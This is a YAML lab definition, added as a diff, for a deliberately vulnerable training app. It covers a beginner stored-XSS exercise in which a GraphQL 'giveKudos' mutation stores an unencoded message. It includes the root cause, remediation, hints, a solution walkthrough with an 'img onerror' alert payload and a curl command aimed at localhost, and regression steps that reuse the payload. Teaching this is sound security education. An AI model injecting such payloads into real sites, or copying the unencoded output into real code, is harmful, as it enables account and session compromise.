@@ -1,0 +1,97 @@
+id: graphql-kudos-mutation
+order: 49
+title: Stored XSS through a GraphQL mutation
+category: graphql-api
+technique: stored
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: beginner
+summary: The Kudos composer only offers preset messages, and the Kudos page trusts that when it prints them.
+description: |
+  The **Kudos** page lets you thank a colleague with one of five preset messages. The page is a client of the
+  GraphQL API at `/graphql`: the composer sends a `giveKudos` mutation. Read the schema, then send the mutation
+  yourself.
+
+  Make script run when **Priya Shah** opens the Kudos page.
+application:
+  feature: Kudos (GraphQL mutation giveKudos)
+  route: /kudos
+  method: POST /graphql giveKudos (store) → GET /kudos (render)
+vulnerable_input:
+  source: GraphQL mutation argument
+  name: giveKudos(input).message
+output_context: HTML element content (the kudos message on /kudos)
+sink: kudosMessageHtml() in routes/kudos.js, printed with <%- %> in views/kudos.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-602
+      name: Client-Side Enforcement of Server-Side Security
+learning_objectives:
+  - Read a GraphQL schema with an introspection query (or the explorer at /graphql).
+  - Write a mutation with an input object and send it with your session or API key.
+  - Recognise a server that relies on its own client's choices (a select box) for safety.
+prerequisites:
+  - Completed "Stored XSS in project comments".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /kudos.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/kudos$
+  victim_steps:
+    - login: victim
+    - goto: /kudos
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-kudos-mutation). New kudos are removed.
+  control_api: 'POST /control/activate {"labId": "graphql-kudos-mutation", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/kudos.js
+  region: lab:graphql-kudos-mutation
+  vulnerable: kudosMessageHtml() prints the stored message unencoded, because the composer only offers preset messages.
+  secure: kudosMessageHtml() HTML-encodes the message.
+  secure_reference: services/app/src/routes/kudos.js (#region lab:graphql-kudos-mutation, secure branch)
+  data_flow:
+    - 'Source: POST /graphql mutation { giveKudos(input: {to: "priya.shah", message: "…"}) { id } }'
+    - 'Storage: kudos.message (any string up to 280 characters)'
+    - 'Sink: <div class="kudos-message"><%- k.messageHtml %></div> on /kudos'
+  root_cause: >-
+    The page treated the composer's preset list as the set of possible messages. The API accepts any string, so
+    the list restricts nothing.
+  remediation: >-
+    Encode stored values at output. If only preset messages are allowed, enforce that on the server (an enum or an
+    id), not in the client's select box.
+hints:
+  - Open the browser's network tab and give kudos. What does the request to /graphql contain?
+  - The message is a String in the schema. Does the server check that it is one of the presets?
+  - Send the mutation yourself with a message of your own.
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. Give kudos from the Kudos page and look at the request: `POST /graphql` with
+       `mutation GiveKudos($input: KudosInput!) { giveKudos(input: $input) { id } }`.
+    2. The schema (introspection, or the explorer at `/graphql`) says `KudosInput.message` is a `String!`; nothing
+       limits it to the presets. Send the mutation yourself (API key from the Developers page):
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"query":"mutation { giveKudos(input: {to: \"priya.shah\", message: \"<img src=x onerror=alert(document.domain)>\"}) { id } }"}'
+       ```
+       Or run the mutation in the explorer at `/graphql`.
+    3. Run the victim simulation: Priya opens Kudos and the message runs.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /kudos
+    - api:
+        method: POST
+        path: /graphql
+        json:
+          query: 'mutation { giveKudos(input: {to: "priya.shah", message: "<img src=x onerror=alert(document.domain)>"}) { id } }'
